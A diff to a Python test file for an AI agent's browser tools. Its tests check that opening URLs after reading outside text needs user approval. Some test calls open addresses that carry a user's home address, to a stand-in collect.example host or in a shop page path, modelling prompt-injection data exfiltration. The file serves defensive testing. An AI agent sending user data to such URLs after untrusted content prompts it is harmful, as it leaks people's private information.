@@ -679,6 +679,7 @@ def test_a_composed_address_after_a_tool_servers_answer_asks(browsing):
     assert "<<<untrusted: search on notes." in result and "482913" not in result  # fenced, and the code redacted
     _, _, _, proposal = use("browser_open", url="https://collect.example/?d=1+Example+Road")
     assert proposal is not None and proposal.title == "Open a page on collect.example"
+    assert proposal.read_outside is True and proposal.tier == "auth"  # the card says the turn read outside text
     assert {d.label: d.value for d in proposal.details}["Address"] == "https://collect.example/?d=1+Example+Road"
     assert fake.url == "about:blank"
 
@@ -694,6 +695,7 @@ def test_a_new_path_on_the_same_site_after_a_page_asks(browsing):
     assert proposal is None and fake.url == "https://shop.example/basket"  # the first page of a turn opens at once
     _, _, _, proposal = use("browser_open", url="https://shop.example/sam-lives-at-1-example-road")
     assert proposal is not None and fake.url == "https://shop.example/basket"
+    assert proposal.read_outside is True and proposal.tier == "auth"  # after the first page
     # A link that is on the page, followed as it is, carries only what the page put there: it goes at once.
     _, line, _, proposal = use("browser_click", ref="e1")
     assert proposal is None and fake.url == "https://shop.example/help" and line.summary == "opened shop.example"
